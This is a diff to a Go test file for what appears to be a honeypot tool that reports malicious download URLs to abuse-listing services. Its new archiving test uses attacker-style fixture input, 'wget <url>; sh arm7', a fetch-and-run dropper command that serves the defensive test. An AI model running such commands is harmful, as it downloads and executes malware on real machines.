@@ -90,6 +90,7 @@ func TestDownStates(t *testing.T) {
 		"up":      {Sent: at(-1), Listed: "online", Larted: true},
 		"down":    {Told: map[string]string{"host": at(-1)}, Listed: "offline"},
 		"unknown": {Sent: at(-1), Listed: "unknown"},
+		"filed":   {Sent: at(-9), Filed: at(-1), Listed: "online"},
 	} {
 		if got := n.state(now); got != want {
 			t.Errorf("%+v: %s, want %s", n, got, want)
@@ -487,5 +488,55 @@ func TestDownAPI(t *testing.T) {
 	}
 	if s := do(h, "GET", "/api/lab", basicPW).Body.String(); !strings.Contains(s, `"urls":[{`) || !strings.Contains(s, `"auto":{"key":true,"max":30,"on":true,"used":0}`) {
 		t.Error(s)
+	}
+}
+
+// A report that was wrong, or leads nowhere, can leave the list. What it earned stays.
+func TestArchiveAReport(t *testing.T) {
+	_, sent, _ := listURLhaus(t)
+	b := urlBrain(t, "9.9.9.9", "wget "+downURL+"; sh arm7")
+	mark := func(on bool) error { b.mu.Lock(); defer b.mu.Unlock(); return b.downMark(downURL, "file", on) }
+	if mark(true) == nil {
+		t.Error("archived what was never reported")
+	}
+	if err := b.downSend(context.Background(), downURL); err != nil {
+		t.Fatal(err)
+	}
+	stats := func() downStats { b.mu.Lock(); defer b.mu.Unlock(); _, st := b.downViews(time.Now()); return st }
+	won, worth := stats().Won, stats().Play
+	if won != decideXP || worth == 0 {
+		t.Fatal(won, worth)
+	}
+	if err := mark(true); err != nil {
+		t.Fatal(err)
+	}
+	v, st := downRow(t, b, downURL), stats()
+	if v.State != "filed" || v.Sent == "" || v.Reported == "" || v.Decided != decideXP || st.Won != won || st.Play != 0 || st.Reported != 1 || st.Waiting != 0 {
+		t.Errorf("%+v %+v", v, st)
+	}
+	for _, s := range v.Shots {
+		if s.State == "ready" {
+			t.Errorf("%s can still be told", s.ID)
+		}
+	}
+	// nothing is asked about it any more, and an attacker using it again changes nothing
+	b.mu.Lock()
+	b.cfg.NetcraftEmail, b.S.URLAuto.On = "me@example.com", true
+	n := b.S.URLInfo[downURL]
+	n.Sent, n.Checked, n.Tried = "2026-01-01T00:00:00Z", "", ""
+	b.seeURLs("adb", "9.9.9.8", "wget "+downURL)
+	b.mu.Unlock()
+	b.downTick(context.Background(), time.Now())
+	if b.downShoot(context.Background(), downURL, "netcraft") == nil || downRow(t, b, downURL).State != "filed" || n.Checked != "" || len(*sent) != 1 {
+		t.Error("an archived report is still followed", *sent)
+	}
+	if err := mark(false); err != nil || downRow(t, b, downURL).State != "sent" || stats().Play != worth || stats().Won != won {
+		t.Errorf("%v %+v", err, stats())
+	}
+	b.mu.Lock()
+	n.Listed, n.Up, n.Checked = "offline", time.Now().UTC().Format(time.RFC3339), time.Now().UTC().Format(time.RFC3339)
+	b.mu.Unlock()
+	if mark(true) == nil {
+		t.Error("archived one that already went offline")
 	}
 }
